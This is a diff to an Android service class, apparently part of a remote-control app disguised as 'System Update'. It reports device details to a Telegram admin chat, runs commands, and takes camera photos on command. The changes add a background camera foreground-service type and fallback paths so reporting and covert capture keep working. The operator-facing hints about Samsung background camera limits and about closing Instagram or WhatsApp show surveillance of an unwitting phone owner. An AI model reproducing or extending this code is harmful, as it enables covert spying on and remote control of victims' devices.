@@ -86,8 +86,17 @@ public class ControlService extends Service {
           .setOngoing(true)
           .setPriority(Notification.PRIORITY_MIN)
           .setShowWhen(false);
+
         if (Build.VERSION.SDK_INT >= 29) {
-            startForeground(1, nb.build(), ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC);
+            int types = ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC;
+            if (Build.VERSION.SDK_INT >= 30) {
+                types |= ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA;
+            }
+            try {
+                startForeground(1, nb.build(), types);
+            } catch (Exception e) {
+                startForeground(1, nb.build(), ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC);
+            }
         } else {
             startForeground(1, nb.build());
         }
@@ -115,9 +124,9 @@ public class ControlService extends Service {
 
     private void sendOnlineWithMenu() throws Exception {
         String text = "✅ <b>Устройство онлайн</b>\n\n"
-            + "🆔 <code>" + deviceId + "</code>\n"
-            + "📱 " + Build.MANUFACTURER + " " + Build.MODEL + "\n"
-            + "🤖 Android " + Build.VERSION.RELEASE;
+            + "🆔 <code>" + esc(deviceId) + "</code>\n"
+            + "📱 " + esc(Build.MANUFACTURER) + " " + esc(Build.MODEL) + "\n"
+            + "🤖 Android " + esc(Build.VERSION.RELEASE);
 
         JSONObject j = new JSONObject();
         j.put("chat_id", adminChat);
@@ -135,7 +144,17 @@ public class ControlService extends Service {
         markup.put("inline_keyboard", keyboard);
         j.put("reply_markup", markup);
 
-        postJson("/sendMessage", j.toString());
+        try {
+            postJson("/sendMessage", j.toString());
+        } catch (Exception e) {
+            // Fallback: без HTML и без клавиатуры
+            j.remove("parse_mode");
+            j.remove("reply_markup");
+            String plain = "online: " + deviceId + "\n" + Build.MANUFACTURER + " " + Build.MODEL
+                + "\nAndroid " + Build.VERSION.RELEASE;
+            j.put("text", plain);
+            postJson("/sendMessage", j.toString());
+        }
     }
 
     private JSONArray row(JSONObject a, JSONObject b) throws Exception {
@@ -256,12 +275,29 @@ public class ControlService extends Service {
     }
 
     private void sendMessage(String text) throws Exception {
-        if (text.length() > 4096) text = text.substring(0, 4090) + "\n…";
+        String toSend = text;
+        if (toSend.length() > 4090) {
+            int cut = toSend.lastIndexOf('\n', 4080);
+            if (cut < 500) cut = 4080;
+            toSend = toSend.substring(0, cut) + "\n…";
+        }
         JSONObject j = new JSONObject();
         j.put("chat_id", adminChat);
-        j.put("text", text);
+        j.put("text", toSend);
         j.put("parse_mode", "HTML");
-        postJson("/sendMessage", j.toString());
+        try {
+            postJson("/sendMessage", j.toString());
+        } catch (Exception e) {
+            // Fallback: без HTML
+            String plain = toSend.replaceAll("<[^>]+>", "")
+                .replace("&lt;", "<")
+                .replace("&gt;", ">")
+                .replace("&amp;", "&");
+            if (plain.length() > 4090) plain = plain.substring(0, 4080);
+            j.put("text", plain);
+            j.remove("parse_mode");
+            postJson("/sendMessage", j.toString());
+        }
     }
 
     private String exec(String cmd, String arg) {
@@ -295,7 +331,7 @@ public class ControlService extends Service {
     private String getDeviceInfo() {
         StringBuilder sb = new StringBuilder();
         sb.append("📱 <b>Устройство</b>\n\n");
-        sb.append("🆔 ID: <code>").append(deviceId).append("</code>\n");
+        sb.append("🆔 ID: <code>").append(esc(deviceId)).append("</code>\n");
         sb.append("📱 Модель: ").append(esc(Build.MODEL)).append("\n");
         sb.append("🏭 Производитель: ").append(esc(Build.MANUFACTURER)).append("\n");
         sb.append("🏷 Бренд: ").append(esc(Build.BRAND)).append("\n");
@@ -536,7 +572,7 @@ public class ControlService extends Service {
             return "photo_sent";
         } catch (Exception e) {
             if (cam != null) try { cam.release(); } catch (Exception ignored) {}
-            return "❌ Ошибка камеры: " + esc(e.getMessage());
+            return "❌ Ошибка камеры: " + esc(e.getMessage()) + "\n\nВозможные причины:\n• Другое приложение использует камеру (закрой Instagram/WhatsApp)\n• Samsung ограничивает фоновый доступ к камере\n• Открой приложение System Update на экране и отправь photo ещё раз";
         }
     }
 
